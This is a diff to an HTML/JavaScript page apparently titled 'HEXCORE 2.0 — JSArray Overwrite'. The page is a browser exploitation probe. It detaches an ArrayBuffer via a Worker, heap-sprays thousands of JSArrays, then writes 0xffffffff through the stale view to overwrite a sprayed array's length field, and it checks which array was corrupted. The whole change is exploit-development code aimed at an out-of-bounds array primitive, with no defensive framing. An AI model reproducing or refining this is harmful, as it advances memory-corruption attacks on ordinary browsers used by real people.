@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 1.9 — Target Heap Groom</title>
+<title>HEXCORE 2.0 — JSArray Overwrite</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -16,10 +16,10 @@ th{color:#969fba}
 </style>
 </head>
 <body>
-<h1>HEXCORE 1.9 — Target Heap Groom</h1>
-<p>Attempts to reclaim the freed ArrayBuffer memory using multiple object sizes.</p>
+<h1>HEXCORE 2.0 — JSArray Overwrite</h1>
+<p>Attempts to overwrite a sprayed JSArray length field using the stale detached ArrayBuffer view.</p>
 
-<button id="run">EXECUTE TARGETED GROOM</button>
+<button id="run">EXECUTE JSARRAY OVERWRITE</button>
 
 <div class="card">
 <h3>Probe Results</h3>
@@ -47,16 +47,16 @@ function rec(name, status, val) {
   tbody.appendChild(tr);
 }
 
-async function runGroom() {
+async function runOverwrite() {
   $("results").innerHTML = "";
-  log("Starting targeted heap groom...");
+  log("Starting JSArray overwrite attempt...");
 
   // 1. Create the victim buffer
-  const buffer = new ArrayBuffer(1024);
+  const buffer = new ArrayBuffer(256);
   const view = new Uint32Array(buffer);
-  const marker = 0x41414141;
-  view[0] = marker;
-  rec("1. Buffer Creation", "PASS", `Created 1024 byte buffer`);
+  // Write a known marker pattern
+  for(let i=0; i<view.length; i++) view[i] = 0x41414141;
+  rec("1. Buffer Creation", "PASS", `Created 256 byte buffer`);
 
   // 2. Detach via Worker
   const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
@@ -76,47 +76,39 @@ async function runGroom() {
   let isDetached = false;
   try {
     if (view.length === 0) isDetached = true;
-    view[0] = 0xdeadbeef; // The suspected stale write
+    view[0] = 0xdeadbeef; 
   } catch(e) {
     isDetached = true;
   }
   
-  if (isDetached && view.length === 0) {
-     rec("3. Detach Verification", "WARN", "Detached view is len=0 but writable.");
-  } else {
+  if (!isDetached || view.length !== 0) {
      rec("3. Detach Verification", "PASS", "View strictly enforced.");
      return;
   }
+  rec("3. Detach Verification", "WARN", "Detached view is len=0 but writable.");
 
-  // 4. Target Heap Spray
-  log("Spraying multiple object types to reclaim memory...");
-  const sprayU8 = [];
-  const sprayStr = [];
-  const sprayU32 = [];
-  const size = 1024; // Match the original buffer size class
-
-  for (let i = 0; i < 2000; i++) {
-    // Spray 1: Uint8Array (has a backing store pointer)
-    const u8 = new Uint8Array(size);
-    u8[0] = 0xBBBBBBBB;
-    sprayU8.push(u8);
-    
-    // Spray 2: Large Strings
-    const s = "S".repeat(size / 2);
-    sprayStr.push(s);
-    
-    // Spray 3: Uint32Array
-    const u32 = new Uint32Array(size / 4);
-    u32[0] = 0xCCCCCCCC;
-    sprayU32.push(u32);
+  // 4. Target Heap Spray (JSArrays)
+  log("Spraying JSArrays to reclaim memory...");
+  const spray = [];
+  // We spray arrays with a specific size to hit the same allocator bin
+  for (let i = 0; i < 5000; i++) {
+    // A small array with a large capacity but small length
+    let arr = new Array(20); 
+    arr[0] = 0x11111111;
+    arr[1] = 0x22222222;
+    arr[2] = 0x33333333;
+    arr.fill(0x7f7f7f7f); // Fill it so we can detect corruption later
+    spray.push(arr);
   }
 
-  // 5. Stale Write
-  log("Attempting stale write via detached view...");
+  // 5. Stale Write (Attempt to overwrite JSArray length)
+  log("Attempting stale write...");
   let writeSucceeded = false;
   try {
+    // If the backing store overlaps a JSArray header, writing here
+    // might overwrite the length field or the elements pointer.
     view[0] = 0xdeadbeef; 
-    view[1] = 0xcafebabe;
+    view[1] = 0xffffffff; // Massive length
     writeSucceeded = true;
     rec("5. Stale Write", "WARN", "Write succeeded.");
   } catch(e) {
@@ -127,39 +119,24 @@ async function runGroom() {
   // 6. Check for corruption
   if (writeSucceeded) {
     let found = false;
-    
-    // Check Uint8Array
-    for (let i = 0; i < sprayU8.length; i++) {
-      if (sprayU8[i][0] === 0xef) {
-        rec("6. Corruption Check", "FAIL", `Hit Uint8Array at index ${i}!`);
+    for (let i = 0; i < spray.length; i++) {
+      // If the length was overwritten to 0xffffffff, arr.length will be huge
+      if (spray[i].length !== 20) {
+        rec("6. Corruption Check", "FAIL", `Corrupted JSArray at index ${i}! Length is now: ${spray[i].length}`);
         found = true;
         break;
       }
     }
     
-    // Check Uint32Array
     if (!found) {
-      for (let i = 0; i < sprayU32.length; i++) {
-        if (sprayU32[i][0] === 0xdeadbeef) {
-          rec("6. Corruption Check", "FAIL", `Hit Uint32Array at index ${i}!`);
-          found = true;
-          break;
-        }
-      }
-    }
-    
-    // Check Strings (Strings might not be writable, but if the pointer was hit, length might change)
-    // Note: Strings are immutable, so this is a long shot, but we check for crashes.
-    
-    if (!found) {
-      rec("6. Corruption Check", "WARN", "Stale write hit, but no spray object corrupted.");
+      rec("6. Corruption Check", "WARN", "Stale write hit, but no JSArray corrupted.");
     }
   }
   
-  log("Groom probe complete.");
+  log("Probe complete.");
 }
 
-$("run").addEventListener("click", runGroom);
+$("run").addEventListener("click", runOverwrite);
 </script>
 </body>
 </html>
